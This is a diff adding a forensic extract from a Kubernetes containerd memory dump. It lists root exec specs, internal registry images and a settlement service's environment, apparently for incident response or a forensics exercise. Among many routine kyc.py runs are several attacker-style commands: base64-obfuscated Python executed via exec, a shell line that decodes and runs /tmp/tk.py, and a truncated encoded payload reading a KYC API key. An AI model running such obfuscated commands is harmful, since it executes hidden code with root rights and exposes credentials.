@@ -1,0 +1,213 @@
+# k8s02 containerd memory (pid 3510): pod/container specs (secrets redacted)
+# Source: Memory Dumps/k8s02.zip -> k8s02-containerd-F.DCBACBPGNIL46/uploads/process/3510
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python3","-c","exec(__import__('base64').b64decode('aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3ByaW50KDErMSknLHNoZWxsPVRydWUsY2FwdHVyZV9vdXRwdXQ9VHJ1ZSx0aW1lb3V0PTU1KQpzeXMuc3Rkb3V0LndyaXRlKHIuc3Rkb3V0LmRlY29kZSgndXRmLTgnLCdyZXBsYWNlJykrci5zdGRlcnIuZGVjb2RlKCd1dGYtOCcsJ3JlcGxhY2UnKSkK').decode())"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["/bin/sh","-c","base64\t-d\t/tmp/tk.b64\u003e/tmp/tk.py;python3\t/tmp/tk.py\n"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py","seed"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## exec runtime-spec (root)
+{"user":{"uid":0,"gid":0,"additionalGids":[0]},"args":["python","/app/kyc.py"]
+
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/mizanpay-api:2.3.1"}
+## image seen: specified_image":"registry.corp.mizanchain.com:30500/mizan/kyc-docs:1.1.0"}
+
+## settlement-engine SMB env
+SMB_USER","value":"svc_settle"},{"key":"SMB_DOMAIN","value":"MIZAN"},{"key":"SMB_PASSWORD","value":"<REDACTED-SMB-PASSWORD>"},{"key":"SMB_SHARE","value":"\\\\fs01.corp.mizanchain.com\\Treasury\\Settlements"},{"key":"BANK_SFTP_HOST","value":"sftp.bank099.example"},{"key":"KUBERNETES_SERVICE_HOST","value":"10.43.0.1"},{"key":"KUBERNETES_PORT","value":"tcp://10.43.0.1:443"},{"key":"KUBERNETES_PORT_443_TCP_PROTO","value":"tcp"},{"key":"KUBERNETES_SERVICE_PORT","value":"443"},{"key":"KUBERNETES_PORT_443_TCP_ADDR","value":"10.43.0.1"},{"key":"MIZANPAY_API_PORT_8443_TCP","value":"tcp://10.43.8.144:8443"},{"key":"MIZANPAY_API_PORT_8443_TCP_PROTO","value":"tcp"},{"key":"MIZANPAY_API_PORT_8443_TCP_PORT","value":"8443"},{"key":"KUBERNETES_PORT_443_TCP","value":"tcp://10.43.0.1:443"},{"key":"MIZANPAY_API_SERVICE_HOST","value":"10.43.8.144"},{"key":"MIZANPAY_API_SERVICE_PORT","value":"8443"},{"key":"MIZANPAY_API_PORT","value
+
+## kyc/py exec spec
+"args":["python3","-c","exec(__import__('base64').b64decode('aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3ByaW50KDErMSknLHNoZWxsPVRydWUsY2FwdHVyZV9vdXRwdXQ9VHJ1ZSx0aW1lb3V0PTU1KQpzeXMuc3Rkb3V0LndyaXRlKHIuc3Rkb3V0LmRlY29kZSgndXRmLT
+
+## kyc/py exec spec
+"args":["python3","-c","exec(__import__('base64').b64decode('aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJywnLWMnLCdpbXBvcnQgdXJsbGliLnJlcXVlc3QgYXMgdSwgb3Ncbks9b3MuZW52aXJvbi5nZXQoIktZQ19BUElfS0VZIiwiIilcbnByaW50KCJLRV
+
